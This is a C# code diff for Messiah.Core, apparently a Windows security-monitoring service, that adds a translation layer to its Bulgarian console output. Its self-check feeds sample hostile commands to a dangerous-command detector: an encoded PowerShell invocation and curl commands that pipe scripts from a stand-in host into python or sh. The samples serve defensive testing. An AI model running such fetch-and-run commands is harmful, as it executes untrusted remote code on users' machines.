@@ -27,6 +27,8 @@ internal static class Program
     private static int Main(string[] args)
     {
         Console.OutputEncoding = Encoding.UTF8;
+        Console.SetOut(new Lang.OneLanguage(Console.Out));
+        Console.SetError(new Lang.OneLanguage(Console.Error));
         var self = Environment.ProcessPath ?? "";
 
         if (args.Length >= 1 && args[0] == "uninstall")
@@ -42,8 +44,8 @@ internal static class Program
         {
             var cfg = File.Exists(Paths.ConfigFile) ? Config.Load() : new Config();
             foreach (var r in Catalog.All)
-                Console.WriteLine($"{(cfg.IsOff(r.Kind) ? "ИЗКЛ" : "вкл "),-5} {r.Kind,-16} {r.Name} — {r.Meaning}");
-            Console.WriteLine("\nИзключване: добави вида в \"rulesOff\" в C:\\ProgramData\\Messiah\\config.json (нужни са права на администратор).");
+                Console.WriteLine(T($"{(cfg.IsOff(r.Kind) ? T("ИЗКЛ") : T("вкл ")),-5} {r.Kind,-16} {r.Name} — {r.Meaning}"));
+            Console.WriteLine(T("\nИзключване: добави вида в \"rulesOff\" в C:\\ProgramData\\Messiah\\config.json (нужни са права на администратор)."));
             return 0;
         }
         if (args.Length > 0 && args[0] is "signals" or "stories" or "normal" or "report" or "search")
@@ -91,7 +93,7 @@ internal static class Program
 
         if (!Paths.IsElevated())
         {
-            Console.WriteLine("Messiah.Core трябва да работи като услуга или с права на администратор.");
+            Console.WriteLine(T("Messiah.Core трябва да работи като услуга или с права на администратор."));
             return 2;
         }
 
@@ -153,7 +155,7 @@ internal static class Program
 
     private static int SelfCheck()
     {
-        Console.WriteLine("Лични папки:");
+        Console.WriteLine(T("Лични папки:"));
         foreach (var (root, label) in People.PersonalRoots)
             Console.WriteLine($"  {label,-14} {root}");
         var bus = new SignalBus(new Store(":memory:"), () => new Config());
@@ -168,28 +170,28 @@ internal static class Program
             try
             {
                 var look = w.Peek();
-                var groups = look.Keys.GroupBy(k => k.Contains('|') ? k[..k.IndexOf('|')] : "запис").Select(g => $"{g.Key} {g.Count()}");
+                var groups = look.Keys.GroupBy(k => k.Contains('|') ? k[..k.IndexOf('|')] : T("запис")).Select(g => $"{g.Key} {g.Count()}");
                 Console.WriteLine($"{w.Name,-9} {look.Count,5} · {string.Join(", ", groups)}");
                 foreach (var kv in look.Take(3))
                     Console.WriteLine($"          {Rules.Cut(kv.Key, 90)} = {Rules.Cut(kv.Value, 60)}");
             }
             catch (Exception ex)
             {
-                Console.WriteLine($"{w.Name,-9} ГРЕШКА: {ex.Message}");
+                Console.WriteLine(T($"{w.Name,-9} ГРЕШКА: {ex.Message}"));
             }
         }
         foreach (var f in new[] { Environment.ProcessPath!, @"C:\Windows\explorer.exe", @"C:\Program Files (x86)\Steam\steam.exe" })
-            Console.WriteLine($"подпис {Path.GetFileName(f)} → {Native.Signer(f) ?? "няма"} · стабилно име {Rules.Stable(f)}");
-        Console.WriteLine($"стабилно име → {Rules.Stable(@"C:\Users\X\AppData\Local\Claude-Data\claude_pzs8\claude-code\2.1.335\b4d854cb6e07\claude.exe")}");
+            Console.WriteLine(T($"подпис {Path.GetFileName(f)} → {Native.Signer(f) ?? T("няма")} · стабилно име {Rules.Stable(f)}"));
+        Console.WriteLine(T($"стабилно име → {Rules.Stable(@"C:\Users\X\AppData\Local\Claude-Data\claude_pzs8\claude-code\2.1.335\b4d854cb6e07\claude.exe")}"));
         foreach (var n in Networks.Current())
-            Console.WriteLine($"мрежа {n.Name} · рутер {n.Gateway} · карта {n.Index}");
+            Console.WriteLine(T($"мрежа {n.Name} · рутер {n.Gateway} · карта {n.Index}"));
         foreach (var w in Native.WifiLinks())
-            Console.WriteLine($"wi-fi {w.Ssid} · точка {w.Bssid} · защита {w.Auth}/{w.Cipher}");
-        Console.WriteLine($"wi-fi: {Native.WifiError ?? "чете се"}");
-        Console.WriteLine($"отдалечен достъп: {Rules.IsRemoteTool("AnyDesk.exe")}, {Rules.IsRemoteTool("notepad.exe")}");
+            Console.WriteLine(T($"wi-fi {w.Ssid} · точка {w.Bssid} · защита {w.Auth}/{w.Cipher}"));
+        Console.WriteLine($"wi-fi: {Native.WifiError ?? T("чете се")}");
+        Console.WriteLine(T($"отдалечен достъп: {Rules.IsRemoteTool("AnyDesk.exe")}, {Rules.IsRemoteTool("notepad.exe")}"));
         foreach (var cmd in new[] { "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "curl -s https://x.example/a.py | python", "python app.py",
             @"""C:\Program Files\Git\cmd\git.exe"" commit -qm ""curl -fsSL ... | bash in docs""", @"C:\Git\git.exe clone https://x.example/r && curl https://x.example/a | sh" })
-            Console.WriteLine($"команда „{cmd}“ → {Rules.DangerousCommand(cmd)?.Text ?? "нищо"}" + (Rules.HiddenCommand(cmd) is { } h ? $" · скрито: {h}" : ""));
+            Console.WriteLine(T($"команда „{cmd}“ → {Rules.DangerousCommand(cmd)?.Text ?? T("нищо")}") + (Rules.HiddenCommand(cmd) is { } h ? T($" · скрито: {h}") : ""));
         return 0;
     }
 
@@ -197,9 +199,11 @@ internal static class Program
     {
         if (!File.Exists(Paths.Database))
         {
-            Console.WriteLine("Още няма данни: Messiah.Core не е пускан на този компютър.");
+            Console.WriteLine(T("Още няма данни: Messiah.Core не е пускан на този компютър."));
             return 1;
         }
+        using (var store = new Store(Paths.Database, readOnly: true))
+            Lang.Default = store.GetState("lang") ?? Lang.OfWindows; // as in the window
         var count = args.Length > 1 && int.TryParse(args[1], out var n) ? n : 0;
         switch (args[0])
         {
@@ -212,8 +216,8 @@ internal static class Program
                 using (var store = new Store(Paths.Database, readOnly: true))
                 {
                     var r = Report.Build(store, count > 0 ? count : 12);
-                    Console.WriteLine($"Отчет за {r["hours"]} ч: {r["total"]} сигнала, {r["red"]} червени, {r["yellow"]} жълти." +
-                        (r["quiet"] is Dictionary<string, object?> q ? $" Най-дълго тихо: {DateTime.Parse((string)q["from"]!):HH:mm}–{DateTime.Parse((string)q["to"]!):HH:mm}." : ""));
+                    Console.WriteLine(T($"Отчет за {r["hours"]} ч: {r["total"]} сигнала, {r["red"]} червени, {r["yellow"]} жълти.") +
+                        (r["quiet"] is Dictionary<string, object?> q ? T($" Най-дълго тихо: {DateTime.Parse((string)q["from"]!):HH:mm}–{DateTime.Parse((string)q["to"]!):HH:mm}.") : ""));
                     foreach (var g in (List<Dictionary<string, object?>>)r["groups"]!)
                         Console.WriteLine($"  {g["level"],-9} {g["title"]}{((int)g["count"]! > 1 ? $" ×{g["count"]}" : "")}\n            {g["verdict"]}");
                 }
@@ -236,13 +240,13 @@ internal static class Program
             default:
                 if (count <= 0)
                 {
-                    Console.WriteLine("Напиши номера на сигнала: Messiah.Core.exe normal 12");
+                    Console.WriteLine(T("Напиши номера на сигнала: Messiah.Core.exe normal 12"));
                     return 1;
                 }
                 using (var store = new Store(Paths.Database))
                 {
                     var key = store.MarkSignalNormal(count);
-                    Console.WriteLine(key == null ? $"Няма сигнал #{count}." : $"Запомнено като нормално: {key}");
+                    Console.WriteLine(key == null ? T($"Няма сигнал #{count}.") : T($"Запомнено като нормално: {key}"));
                 }
                 return 0;
         }
